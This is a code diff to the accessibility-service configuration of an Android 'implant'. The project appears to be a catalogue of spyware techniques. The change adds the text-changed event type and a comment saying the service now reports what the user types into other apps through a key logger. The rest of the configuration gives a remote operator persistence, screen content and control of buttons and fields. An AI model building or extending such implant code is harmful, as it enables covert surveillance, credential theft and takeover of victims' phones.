@@ -1,17 +1,19 @@
 <?xml version="1.0" encoding="utf-8"?>
 <!-- The configuration of the accessibility service of the implant.
 
-     The service does two things.  It keeps the implant alive (Android keeps
-     an enabled accessibility service alive) and it gives the operator the
+     The service does three things.  It keeps the implant alive (Android keeps
+     an enabled accessibility service alive), it gives the operator the
      window of the phone: the text the user is looking at and a hand that
-     presses the buttons and writes into the fields.
+     presses the buttons and writes into the fields, and while the key
+     logger runs it reports the text that is typed into the fields of the
+     other applications.
 
      That is why the window content is asked for here, and it is why the
      technique is the loudest one of the catalogue: the user of the phone
      sees the service in the settings of Android and Android shows a
      notification while it runs.  The report of the persistence says so. -->
 <accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
-    android:accessibilityEventTypes="typeWindowStateChanged|typeWindowContentChanged|typeViewScrolled"
+    android:accessibilityEventTypes="typeWindowStateChanged|typeWindowContentChanged|typeViewScrolled|typeViewTextChanged"
     android:accessibilityFeedbackType="feedbackGeneric"
     android:accessibilityFlags="flagDefault|flagReportViewIds|flagRetrieveInteractiveWindows"
     android:canRetrieveWindowContent="true"
